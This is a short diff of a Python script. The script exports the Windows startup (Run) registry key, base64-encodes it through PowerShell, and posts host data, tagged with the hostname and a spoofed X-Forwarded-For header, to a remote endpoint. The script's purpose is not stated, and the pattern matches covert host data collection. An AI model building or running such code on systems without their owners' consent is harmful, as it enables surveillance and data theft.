@@ -66,7 +66,8 @@ def send_to_http(data_json):
             'Content-Type': 'application/json',
             'X-Forwarded-For': get_local_ip()  # Use the local IP address
         }
-        requests.post(endpoint_url, json=data_json, headers=headers)
+        print(endpoint_url)
+        aw = requests.post(endpoint_url, json=data_json, headers=headers, params={"file": '{}.json'.format(socket.gethostname())},)
         return True
     except requests.exceptions.RequestException as e:
         print(f"An error occurred while sending data: {e}")
@@ -113,8 +114,8 @@ def send_startup():
     temp_path = os.path.expandvars(r"%temp%")
     os.system('echo yes | reg export HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run %temp%\\temp.reg')
     temp_reg = os.path.expandvars(r"%temp%\\temp.reg")
-    with open(temp_reg, "rb") as f:
-        print(f.read().hex())
+    # with open(temp_reg, "rb") as f:
+    #     print(f.read().hex())
     base64_data = subprocess.run(["powershell", "-Command", f"[Convert]::ToBase64String([System.IO.File]::ReadAllBytes('{temp_reg}'))"], capture_output=True, text=True)
     return {"startup_data": base64_data.stdout}
 
